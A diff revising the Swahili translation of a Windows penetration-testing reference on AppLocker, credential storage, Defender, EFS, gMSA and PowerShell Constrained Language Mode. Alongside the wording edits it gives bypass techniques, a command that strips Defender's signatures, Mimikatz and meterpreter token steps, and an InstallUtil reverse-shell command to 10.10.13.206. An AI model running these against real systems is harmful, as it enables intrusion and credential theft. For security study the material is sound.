@@ -4,14 +4,14 @@
 
 ## <span class="translation-source-anchor" id="applocker-policy"></span>Sera ya AppLocker
 
-Orodha ya kuruhusu programu ni orodha ya programu au faili zinazotekelezeka zilizoidhinishwa kuruhusiwa kuwepo na kuendeshwa kwenye mfumo. Lengo ni kulinda mazingira dhidi ya programu hasidi hatari na programu zisizoidhinishwa ambazo haziendani na mahitaji mahususi ya biashara ya shirika.
+Orodha ya kuruhusu programu ni orodha ya programu au faili zinazotekelezeka zilizoidhinishwa, zinazoruhusiwa kuwepo na kuendeshwa kwenye mfumo. Lengo ni kulinda mazingira dhidi ya programu hasidi na programu zisizoidhinishwa ambazo haziendani na mahitaji mahususi ya biashara ya shirika.
 
-[AppLocker](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/applocker/what-is-applocker) ndiyo **suluhisho la Microsoft la kuruhusu programu zilizoidhinishwa** na huwapa wasimamizi wa mfumo udhibiti wa **programu na faili ambazo watumiaji wanaweza kuendesha**. Hutoa **udhibiti wa kina** juu ya faili zinazotekelezeka, hati, faili za kisakinishi cha Windows, DLL, programu zilizofungashwa na visakinishi vya programu zilizofungashwa.\
-Ni jambo la kawaida kwa mashirika **kuzuia cmd.exe na PowerShell.exe** na ufikiaji wa kuandika kwenye saraka fulani, **lakini haya yote yanaweza kukwepwa**.
+[AppLocker](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/applocker/what-is-applocker) ni **suluhisho la Microsoft la kuweka programu kwenye orodha ya kuruhusiwa** na huwapa wasimamizi wa mfumo udhibiti juu ya **programu na faili ambazo watumiaji wanaweza kuendesha**. Hutoa **udhibiti wa kina** juu ya faili zinazotekelezeka, hati, faili za kisakinishi cha Windows, DLL, programu zilizofungashwa na visakinishi vya programu zilizofungashwa.\
+Ni jambo la kawaida kwa mashirika **kuzuia cmd.exe na PowerShell.exe** pamoja na ufikiaji wa kuandika kwenye saraka fulani, **lakini yote haya yanaweza kukwepwa**.
 
 ### <span class="translation-source-anchor" id="check"></span>Ukaguzi
 
-Angalia ni faili/viendelezi vipi vilivyo kwenye orodha ya kuzuia/kuruhusu:
+Angalia faili/viendelezi vilivyo kwenye orodha ya kuzuia/kuruhusu:
 
 ```bash
 Get-ApplockerPolicy -Effective -xml
@@ -41,13 +41,13 @@ Get-AppLockerFileInformation -EventLog -EventType Audited -Statistics
 
 Kwa jaribio la utekelezaji linalodhibitiwa, linganisha kumbukumbu ya matukio ya AppLocker: **8003/8006** humaanisha kwamba EXE/DLL au hati/MSI ingezuiwa katika hali ya ukaguzi; **8004/8007** humaanisha kwamba ilizuiwa kweli. Jaribu aina ileile ya faili na utambulisho uleule kama njia iliyokusudiwa ya utekelezaji.<sup>[[8]](#references)</sup>
 
-Njia hii ya sajili ina mipangilio na sera zinazotumiwa na AppLocker, na hivyo kutoa njia ya kukagua seti ya sasa ya kanuni zinazotekelezwa kwenye mfumo:
+Njia hii ya sajili ina usanidi na sera zinazotumiwa na AppLocker, hivyo inatoa njia ya kukagua seti ya sasa ya kanuni zinazotekelezwa kwenye mfumo:
 
 - `HKLM\Software\Policies\Microsoft\Windows\SrpV2`
 
 ### <span class="translation-source-anchor" id="bypass"></span>Kukwepa
 
-- **Folda zinazoweza kuandikiwa** ambazo zinaweza kusaidia kukwepa sera ya AppLocker: Ikiwa AppLocker inaruhusu kutekeleza chochote ndani ya `C:\Windows\System32` au `C:\Windows`, kuna **folda zinazoweza kuandikiwa** unazoweza kutumia **kukwepa kizuizi hiki**.
+- **Folda zinazoweza kuandikiwa** zinazofaa kwa kukwepa Sera ya AppLocker: Ikiwa AppLocker inaruhusu kutekeleza chochote ndani ya `C:\Windows\System32` au `C:\Windows`, kuna **folda zinazoweza kuandikiwa** unazoweza kutumia **kukwepa hili**.
 
 ```
 C:\Windows\System32\Microsoft\Crypto\RSA\MachineKeys
@@ -56,43 +56,43 @@ C:\Windows\Tasks
 C:\windows\tracing
 ```
 
-- Faili tekelezi za [**"LOLBAS"**](https://lolbas-project.github.io/) ambazo kwa kawaida **huaminika** zinaweza pia kusaidia kukwepa AppLocker.
+- Binari za [**"LOLBAS"**](https://lolbas-project.github.io/) ambazo **huaminiwa** mara nyingi pia zinaweza kusaidia kukwepa AppLocker.
 - **Kanuni zilizoandikwa vibaya pia zinaweza kukwepwa**
-  - Kwa mfano, **`<FilePathCondition Path="%OSDRIVE%*\allowed*"/>`**, unaweza kuunda **folda inayoitwa `allowed`** popote, nayo itaruhusiwa.
-  - Mashirika pia mara nyingi hulenga **kuzuia faili tekelezi ya `%System32%\WindowsPowerShell\v1.0\powershell.exe`**, lakini husahau **maeneo mengine** ya [**faili tekelezi za PowerShell**](https://www.powershelladmin.com/wiki/PowerShell_Executables_File_System_Locations), kama vile `%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe` au `PowerShell_ISE.exe`.
-- **Utekelezaji wa DLL huwashwa mara chache sana** kutokana na mzigo wa ziada unaoweza kuweka kwenye mfumo na majaribio mengi yanayohitajika ili kuhakikisha kuwa hakuna kitakachoharibika. Kwa hiyo, kutumia **DLL kama milango ya nyuma kutasaidia kukwepa AppLocker**.
-- Unaweza kutumia [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) au [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) kutekeleza msimbo wa **Powershell** katika mchakato wowote na kukwepa AppLocker. Kwa maelezo zaidi angalia: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
+  - Kwa mfano, **`<FilePathCondition Path="%OSDRIVE%*\allowed*"/>`**, unaweza kuunda **folda inayoitwa `allowed`** popote pale na itaruhusiwa.
+  - Mashirika pia mara nyingi hulenga **kuzuia faili inayotekelezeka ya `%System32%\WindowsPowerShell\v1.0\powershell.exe`**, lakini husahau **maeneo mengine** ya [**faili zinazotekelezeka za PowerShell**](https://www.powershelladmin.com/wiki/PowerShell_Executables_File_System_Locations), kama vile `%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe` au `PowerShell_ISE.exe`.
+- **Utekelezaji wa sheria za DLL huwashwa mara chache sana** kwa sababu ya mzigo wa ziada unaoweza kuuweka kwenye mfumo, na kiasi cha majaribio kinachohitajika ili kuhakikisha kuwa hakuna kitu kitakachoharibika. Kwa hiyo kutumia **DLL kama milango ya nyuma kutasaidia kukwepa AppLocker**.
+- Unaweza kutumia [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) au [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) ili **kutekeleza msimbo wa Powershell** katika mchakato wowote na kukwepa AppLocker. Kwa maelezo zaidi, angalia: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="credentials-storage"></span>Hifadhi ya Vitambulisho
 
 ### <span class="translation-source-anchor" id="security-accounts-manager-sam"></span>Kidhibiti cha Akaunti za Usalama (SAM)
 
-Vitambulisho vya ndani vipo katika faili hii; manenosiri yamefichwa kwa hashing.
+Vitambulisho vya ndani vipo kwenye faili hii; manenosiri yamefanywa heshi.
 
-### <span class="translation-source-anchor" id="local-security-authority-lsa---lsass"></span>Mamlaka ya Usalama wa Ndani (LSA) - LSASS
+### <span class="translation-source-anchor" id="local-security-authority-lsa---lsass"></span>Mamlaka ya Usalama ya Ndani (LSA) - LSASS
 
-**Vitambulisho** (vilivyofanyiwa hashing) **huhifadhiwa** katika **kumbukumbu** ya mfumo huu kwa sababu za Kuingia Mara Moja.\
-**LSA** husimamia **sera ya usalama** ya ndani (sera ya manenosiri, ruhusa za watumiaji...), **uthibitishaji**, **tokeni za ufikiaji**...\
-LSA ndiyo **itakayokagua** vitambulisho vilivyotolewa ndani ya faili ya **SAM** (kwa kuingia katika akaunti ya ndani) na **kuwasiliana** na **kidhibiti cha kikoa** ili kuthibitisha mtumiaji wa kikoa.
+**Vitambulisho** (vilivyohashwa) **huhifadhiwa** kwenye **kumbukumbu** ya mfumo huu mdogo kwa sababu za Kuingia Mara Moja (SSO).\
+**LSA** husimamia **sera ya usalama** ya ndani (sera ya nenosiri, ruhusa za watumiaji...), **uthibitishaji**, **tokeni za ufikiaji**...\
+LSA ndiyo **itakayokagua** vitambulisho vilivyotolewa ndani ya faili la **SAM** (kwa kuingia kwenye akaunti ya ndani) na **kuwasiliana** na **kidhibiti cha kikoa** ili kuthibitisha mtumiaji wa kikoa.
 
-**Vitambulisho** **huhifadhiwa** ndani ya **mchakato wa LSASS**: tiketi za Kerberos, heshi za NT na LM, na manenosiri yanayoweza kufumbuliwa kwa urahisi.
+**Vitambulisho** **huhifadhiwa** ndani ya **mchakato wa LSASS**: tiketi za Kerberos, heshi za NT na LM, na manenosiri yanayoweza kusimbuliwa kwa urahisi.
 
 ### <span class="translation-source-anchor" id="lsa-secrets"></span>Siri za LSA
 
 LSA inaweza kuhifadhi baadhi ya vitambulisho kwenye diski:
 
-- Nenosiri la akaunti ya kompyuta ya Active Directory (kidhibiti cha kikoa kisichoweza kufikiwa).
+- Nenosiri la akaunti ya kompyuta ya Active Directory (kidhibiti cha kikoa kisichofikika).
 - Manenosiri ya akaunti za huduma za Windows
-- Manenosiri ya kazi zilizoratibiwa
+- Manenosiri ya kazi zilizopangwa
 - Mengineyo (nenosiri la programu za IIS...)
 
 ### NTDS.dit
 
-Hii ndiyo hifadhidata ya Active Directory. Inapatikana kwenye Vidhibiti vya Kikoa pekee.
+Hii ni hifadhidata ya Active Directory. Inapatikana kwenye Vidhibiti vya Kikoa pekee.
 
 ## Defender
 
-[**Microsoft Defender**](https://en.wikipedia.org/wiki/Microsoft_Defender) ni programu ya kuzuia virusi inayopatikana katika Windows 10 na Windows 11, na katika matoleo ya Windows Server. **Huzuia** zana za kawaida za majaribio ya kupenya kama vile **`WinPEAS`**. Hata hivyo, kuna njia za **kukwepa ulinzi huu**.
+[**Microsoft Defender**](https://en.wikipedia.org/wiki/Microsoft_Defender) ni programu ya kuzuia virusi inayopatikana katika Windows 10 na Windows 11, na katika matoleo ya Windows Server. **Huzuia** zana za kawaida za pentesting kama vile **`WinPEAS`**. Hata hivyo, kuna njia za **kuzikwepa kinga hizi**.
 
 ### <span class="translation-source-anchor" id="check-1"></span>Ukaguzi
 
@@ -115,7 +115,7 @@ NISEngineVersion                : 0.0.0.0
 PSComputerName                  :
 </code></pre>
 
-Ili pia kuorodhesha maelezo yake, unaweza kuendesha:
+Ili kuiorodhesha, unaweza pia kutekeleza:
 
 ```bash
 WMIC /Node:localhost /Namespace:\\root\SecurityCenter2 Path AntiVirusProduct Get displayName /Format:List
@@ -126,29 +126,29 @@ sc query windefend
 "C:\Program Files\Windows Defender\MpCmdRun.exe" -RemoveDefinitions -All
 ```
 
-## <span class="translation-source-anchor" id="encrypted-file-system-efs"></span>Mfumo wa Faili Uliosimbwa kwa Usimbaji (EFS)
+## <span class="translation-source-anchor" id="encrypted-file-system-efs"></span>Mfumo wa Faili Uliosimbwa kwa Njia Fiche (EFS)
 
-EFS hulinda faili kwa kuzisimba kwa usimbaji, kwa kutumia **ufunguo linganifu** unaojulikana kama **Ufunguo wa Usimbaji wa Faili (FEK)**. Ufunguo huu husimbwa kwa kutumia **ufunguo wa umma** wa mtumiaji na kuhifadhiwa katika metadata ya NTFS ya faili ya `$EFS` (`$LOGGED_UTILITY_STREAM`), **siyo** mtiririko wa data mbadala wa kawaida wa `$DATA`.<sup>[[10]](#references)</sup> Usimbuaji unapohitajika, **ufunguo wa faragha** unaolingana na cheti cha kidijitali cha mtumiaji hufungua FEK. Wakala wa urejeshaji data (DRA) aliyesanidiwa ana nakala tofauti iliyosimbwa kwa usimbaji ya FEK katika Sehemu ya Urejeshaji Data.<sup>[[13]](#references)</sup>
+EFS hulinda faili kwa njia ya usimbaji fiche, kwa kutumia **ufunguo wa ulinganifu** unaojulikana kama **Ufunguo wa Usimbaji Fiche wa Faili (FEK)**. Ufunguo huu husimbwa kwa kutumia **ufunguo wa umma** wa mtumiaji na kuhifadhiwa katika metadata ya NTFS ya faili ya `$EFS` (`$LOGGED_UTILITY_STREAM`), **siyo** mtiririko wa data mbadala wa kawaida wa `$DATA`.<sup>[[10]](#references)</sup> Usimbuaji unapohitajika, **ufunguo wa faragha** unaolingana na cheti cha kidijitali cha mtumiaji hufungua FEK. Wakala wa urejeshaji data (DRA) aliyesanidiwa ana nakala tofauti iliyosimbwa kwa usimbaji ya FEK katika Sehemu ya Urejeshaji Data.<sup>[[13]](#references)</sup>
 
 **Matukio ya usimbuaji bila mtumiaji kuanzisha** ni pamoja na:
 
-- Faili au folda zinapohamishwa hadi kwenye mfumo wa faili usiotumia EFS, kama vile [FAT32](https://en.wikipedia.org/wiki/File_Allocation_Table), husimbuliwa kiotomatiki.
-- Faili zilizosimbwa kwa usimbaji zinazotumwa kupitia mtandao kwa kutumia itifaki ya SMB/CIFS husimbuliwa kabla ya kutumwa.
+- Faili au folda zinapohamishwa kwenye mfumo wa faili usiotumia EFS, kama vile [FAT32](https://en.wikipedia.org/wiki/File_Allocation_Table), hufichuliwa kiotomatiki.
+- Faili zilizosimbwa kwa njia fiche zinazotumwa kupitia mtandao kwa kutumia itifaki ya SMB/CIFS hufichuliwa kabla ya kutumwa.
 
-Mbinu hii ya usimbaji huruhusu **ufikiaji usiohitaji hatua za ziada** wa mmiliki kwenye faili zilizosimbwa kwa usimbaji. Hata hivyo, kubadilisha tu nenosiri la mmiliki na kuingia hakutawezesha usimbuaji.
+Mbinu hii ya usimbaji fiche humwezesha mmiliki **kufikia faili kwa uwazi** . Hata hivyo, kubadilisha tu nenosiri la mmiliki na kuingia hakutawezesha kufichua faili.
 
-**Mambo Muhimu ya Kukumbuka**:
+**Mambo muhimu ya kukumbuka**:
 
-- EFS hutumia FEK linganifu, iliyosimbwa kwa usimbaji kwa kutumia ufunguo wa umma wa mtumiaji.
-- Usimbuaji hutumia ufunguo wa faragha wa mtumiaji kufikia FEK.
-- Usimbuaji wa kiotomatiki hutokea katika hali mahususi, kama vile kunakili hadi FAT32 au kutuma kupitia mtandao.
-- Mmiliki anaweza kufikia faili zilizosimbwa kwa usimbaji bila hatua za ziada.
+- EFS hutumia FEK ya ulinganifu, iliyosimbwa kwa kutumia ufunguo wa umma wa mtumiaji.
+- Ufunguo binafsi wa mtumiaji hutumika kufichua FEK.
+- Kufichua faili kiotomatiki hutokea katika hali mahususi, kama vile kunakili kwenye FAT32 au kutuma kupitia mtandao.
+- Mmiliki anaweza kufikia faili zilizosimbwa kwa njia fiche bila hatua za ziada.
 
-### <span class="translation-source-anchor" id="check-efs-info"></span>Kagua maelezo ya EFS
+### <span class="translation-source-anchor" id="check-efs-info"></span>Angalia maelezo ya EFS
 
 Usihitimishe kuwa EFS inatumika kwa kutazama `%APPDATA%\Microsoft\Protect`: huhifadhi funguo kuu za DPAPI zinazotumiwa na vipengele vingi vya Windows.<sup>[[19]](#references)</sup> Badala yake, kagua faili iliyosimbwa kwa usimbaji kwa kutumia `cipher /c "C:\path\file"` ili kuorodhesha vyeti vya mtumiaji na vya urejeshaji. `cipher /e` na `cipher /d` husimba na kusimbua faili kwa ajili ya mhusika aliye na ufunguo wa faragha unaolingana.<sup>[[11]](#references)</sup>
 
-### <span class="translation-source-anchor" id="decrypting-efs-files"></span>Kusimbua faili za EFS
+### <span class="translation-source-anchor" id="decrypting-efs-files"></span>Kufichua faili za EFS
 
 Ikiwa `cipher /c` inaorodhesha cheti cha urejeshaji na una **ufunguo wa faragha wa DRA unaolingana** katika PFX, leta PFX hiyo kwenye hifadhi ya vyeti ya mtumiaji wa sasa, kisha usimbue faili.<sup>[[11]](#references)[[12]](#references)</sup> Cheti kipya cha DRA hakiwezi kusimbua faili za zamani: ufunguo wake wa umma lazima uwe tayari umejumuishwa wakati faili iliposimbwa kwa usimbaji. Ufikiaji wa NTFS ACL au kuweka upya nenosiri la akaunti pekee hakukupi ufunguo wa faragha unaohitajika.<sup>[[13]](#references)</sup>
 
@@ -158,7 +158,7 @@ certutil -user -importPFX My recovery.pfx
 cipher /d "C:\path\file"
 ```
 
-#### <span class="translation-source-anchor" id="being-authority-system"></span>Kuwa Mfumo wa Mamlaka
+#### <span class="translation-source-anchor" id="being-authority-system"></span>Kuwa Mamlaka ya Mfumo
 
 Mbinu hii inahitaji **mtumiaji mwathiriwa** awe na **mchakato** **unaoendeshwa** kwenye seva pangishi. Ikiwa ndivyo, kutoka kwenye kipindi cha `meterpreter` unaweza kuiga tokeni ya mchakato wa mtumiaji (`impersonate_token` kutoka `incognito`). Vinginevyo, unaweza `migrate` kwenye mchakato wa mtumiaji.
 
@@ -170,15 +170,15 @@ Mimikatz inaweza kuleta cheti na ufunguo binafsi wa mtumiaji, kisha kuvitumia ku
 https://github.com/gentilkiwi/mimikatz/wiki/howto-~-decrypt-EFS-files
 {{#endref}}
 
-## <span class="translation-source-anchor" id="group-managed-service-accounts-gmsa"></span>Akaunti za Huduma Zinazodhibitiwa za Kikundi (gMSA)
+## <span class="translation-source-anchor" id="group-managed-service-accounts-gmsa"></span>Akaunti za Huduma Zinazosimamiwa na Kikundi (gMSA)
 
-Microsoft ilitengeneza **Akaunti za Huduma Zinazodhibitiwa za Kikundi (gMSA)** ili kurahisisha usimamizi wa akaunti za huduma katika miundombinu ya TEHAMA. Tofauti na akaunti za huduma za kawaida ambazo mara nyingi huwashwa mipangilio ya "**Nenosiri haliishi muda wake kamwe**", gMSA hutoa suluhisho salama na rahisi zaidi kusimamia:
+Microsoft ilibuni **Akaunti za Huduma Zinazosimamiwa na Kikundi (gMSA)** ili kurahisisha usimamizi wa akaunti za huduma katika miundombinu ya TEHAMA. Tofauti na akaunti za huduma za kawaida ambazo mara nyingi huwa na mpangilio wa "**Nenosiri haliishi muda wake kamwe**", gMSA hutoa suluhisho salama zaidi na rahisi kusimamia:
 
 - **Usimamizi Otomatiki wa Nenosiri**: gMSA hutumia nenosiri changamano la baiti 240, ambalo kwa kawaida hubadilishwa kila baada ya siku 30. Vidhibiti vya kikoa hulizalisha kwa kutumia nyenzo muhimu ya KDS, hivyo kuondoa hitaji la kusasisha nenosiri mwenyewe.<sup>[[16]](#references)[[20]](#references)</sup>
 - **Usalama Ulioimarishwa**: Akaunti hizi haziathiriwi na kufungiwa na haziwezi kutumika kuingia kwa njia shirikishi, jambo linaloimarisha usalama wake.
-- **Usaidizi wa Seva Pangishi Nyingi**: gMSA zinaweza kushirikiwa kwenye seva pangishi nyingi, hivyo kuzifanya zifae kwa huduma zinazoendeshwa kwenye seva nyingi.
-- **Uwezo wa Kazi Zilizopangwa**: Tofauti na akaunti za huduma zinazodhibitiwa, gMSA zinaunga mkono uendeshaji wa kazi zilizopangwa.
-- **Usimamizi Rahisi wa SPN**: Mfumo husasisha kiotomatiki Jina la Mkuu wa Huduma (SPN) kunapokuwa na mabadiliko katika maelezo ya sAMaccount au jina la DNS la kompyuta, hivyo kurahisisha usimamizi wa SPN.
+- **Usaidizi wa Seva Pangishi Nyingi**: gMSA zinaweza kushirikiwa kwenye seva pangishi nyingi, na kuzifanya zifae kwa huduma zinazoendeshwa kwenye seva nyingi.
+- **Uwezo wa Kazi Zilizopangwa**: Tofauti na akaunti za huduma zinazodhibitiwa, gMSA zinaweza kuendesha kazi zilizopangwa.
+- **Udhibiti Rahisi wa SPN**: Mfumo husasisha kiotomatiki Jina la Msingi la Huduma (SPN) kunapokuwa na mabadiliko kwenye maelezo ya sAMaccount au jina la DNS la kompyuta, hivyo kurahisisha udhibiti wa SPN.
 
 Kidhibiti cha kikoa huunda sifa ya LDAP _**msDS-ManagedPassword**_ wakati wa kuisoma, kwa kutumia nyenzo ya nenosiri inayotokana na KDS; thamani hii si nenosiri lililohifadhiwa kivyake. Kwa kawaida hubadilika kila baada ya siku 30.<sup>[[20]](#references)</sup> [MSDS-MANAGEDPASSWORD_BLOB](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/a9019740-3d73-46ef-a9ae-3ea8eb86ac2e) inayorejeshwa **siyo nenosiri lililosimbwa kwa njia fiche**: uga wake wa `CurrentPassword` una nenosiri lililo katika maandishi wazi.<sup>[[14]](#references)</sup> Ufikiaji hukaguliwa kwa kutumia `msDS-GroupMSAMembership`, kwa hiyo mkuu yeyote aliyepewa haki za kulipata anajumuishwa, si wasimamizi au seva pangishi za huduma pekee.<sup>[[15]](#references)</sup> Muunganisho wa LDAP lazima utoe usiri, kwa mfano kupitia LDAPS au usimbaji fiche wa SASL.<sup>[[20]](#references)</sup>
 
@@ -186,7 +186,7 @@ Kwa maelezo kuhusu uibazaji wa nenosiri nje ya mtandao baada ya ufichuzi wa ufun
 
 ![https://cube0x0.github.io/Relaying-for-gMSA/](../images/asd1.png)<sup>[[3]](#references)</sup>
 
-Unaweza kusoma nenosiri hili kwa kutumia [**GMSAPasswordReader**](https://github.com/rvazarkar/GMSAPasswordReader)**:**
+Unaweza kusoma nenosiri hili kwa kutumia [**GMSAPasswordReader**](https://github.com/rvazarkar/GMSAPasswordReader):
 
 ```
 /GMSAPasswordReader --AccountName jkohler
@@ -208,7 +208,7 @@ active-directory-methodology/laps.md
 
 ## <span class="translation-source-anchor" id="ps-constrained-language-mode"></span>Hali ya Lugha yenye Vizuizi ya PS
 
-PowerShell [**Hali ya Lugha yenye Vizuizi**](https://devblogs.microsoft.com/powershell/powershell-constrained-language-mode/) **huzuia matumizi ya vipengele vingi** vinavyohitajika ili kutumia PowerShell kwa ufanisi, kama vile kuzuia vitu vya COM, kuruhusu tu aina za .NET zilizoidhinishwa, mitiririko ya kazi inayotegemea XAML, madarasa ya PowerShell na mengineyo.
+PowerShell [**Hali ya Lugha yenye Vizuizi**](https://devblogs.microsoft.com/powershell/powershell-constrained-language-mode/) **huzuia vipengele vingi** vinavyohitajika ili kutumia PowerShell ipasavyo, kama vile kuzuia vipengee vya COM, kuruhusu aina za .NET zilizoidhinishwa pekee, mtiririko wa kazi unaotegemea XAML, madarasa ya PowerShell na mengineyo.
 
 ### <span class="translation-source-anchor" id="check-2"></span>**Angalia**
 
@@ -222,15 +222,15 @@ $ExecutionContext.SessionState.LanguageMode
 `powershell.exe -Version 2` ilikuwa njia ya zamani ya kushusha toleo, iliyopatikana tu kwenye seva pangishi zilizokuwa na injini ya hiari ya PowerShell 2 iliyosakinishwa. Haijumuishwi tena katika Windows 11 24H2 au Windows Server 2025 zilizosasishwa; usiichukulie kama njia ya sasa ya kukwepa CLM.<sup>[[17]](#references)</sup> Wakati udhibiti wa programu unatumika, PowerShell huendesha msimbo usioaminika katika Hali ya Lugha yenye Vizuizi, ilhali hati zinazoaminika na sera zinaweza kutekelezwa katika Hali Kamili ya Lugha.<sup>[[18]](#references)</sup>
 
 Kwa usanidi wa zamani, unaweza kutumia [**PSByPassCLM**](https://github.com/padovah4ck/PSByPassCLM).\
-**Ili kuikusanya, huenda ukahitaji** **ku** _**Ongeza Rejeleo**_ -> _Vinjari_ ->_Vinjari_ -> ongeza `C:\Windows\Microsoft.NET\assembly\GAC_MSIL\System.Management.Automation\v4.0_3.0.0.0\31bf3856ad364e35\System.Management.Automation.dll` na **ubadilishe mradi uwe .Net4.5**.
+**Ili kuikusanya, huenda ukahitaji** **** _**Kuongeza Rejeleo**_ -> _Vinjari_ ->_Vinjari_ -> ongeza `C:\Windows\Microsoft.NET\assembly\GAC_MSIL\System.Management.Automation\v4.0_3.0.0.0\31bf3856ad364e35\System.Management.Automation.dll` na **ubadilishe mradi utumie .Net4.5**.
 
-#### <span class="translation-source-anchor" id="direct-bypass"></span>Njia ya moja kwa moja ya kukwepa:
+#### <span class="translation-source-anchor" id="direct-bypass"></span>Kukwepa moja kwa moja:
 
 ```bash
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=true /U c:\temp\psby.exe
 ```
 
-#### <span class="translation-source-anchor" id="reverse-shell"></span>Ganda la nyuma:
+#### <span class="translation-source-anchor" id="reverse-shell"></span>Ganda la kinyume:
 
 ```bash
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=true /revshell=true /rhost=10.10.13.206 /rport=443 /U c:\temp\psby.exe
@@ -272,7 +272,7 @@ SSPI itahusika na kupata itifaki inayofaa kwa mashine mbili zinazotaka kuwasilia
 
 ### <span class="translation-source-anchor" id="main-ssps"></span>SSP kuu
 
-- **Kerberos**: Inayopendekezwa
+- **Kerberos**: Inayopendelewa
   - %windir%\Windows\System32\kerberos.dll
 - **NTLMv1** na **NTLMv2**: Kwa sababu za uoanifu
   - %windir%\Windows\System32\msv1_0.dll
@@ -280,14 +280,14 @@ SSPI itahusika na kupata itifaki inayofaa kwa mashine mbili zinazotaka kuwasilia
   - %windir%\Windows\System32\Wdigest.dll
 - **Schannel**: SSL na TLS
   - %windir%\Windows\System32\Schannel.dll
-- **Negotiate**: Hutumika kujadiliana kuhusu itifaki ya kutumia (Kerberos au NTLM, huku Kerberos ikiwa chaguomsingi)
+- **Negotiate**: Hutumika kujadiliana kuhusu itifaki ya kutumia (Kerberos au NTLM; Kerberos ndiyo chaguomsingi)
   - %windir%\Windows\System32\lsasrv.dll
 
 #### <span class="translation-source-anchor" id="the-negotiation-could-offer-several-methods-or-only-one"></span>Majadiliano yanaweza kutoa mbinu kadhaa au moja tu.
 
 ## <span class="translation-source-anchor" id="uac---user-account-control"></span>UAC - Udhibiti wa Akaunti za Mtumiaji
 
-[Udhibiti wa Akaunti ya Mtumiaji (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) ni kipengele kinachowezesha **kidokezo cha idhini kwa shughuli zinazohitaji ruhusa zilizoinuliwa**.
+[Udhibiti wa Akaunti ya Mtumiaji (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) ni kipengele kinachowezesha **kidokezo cha kutoa idhini kwa shughuli zinazohitaji mamlaka ya juu**.
 
 {{#ref}}
 authentication-credentials-uac-and-efs/uac-user-account-control.md
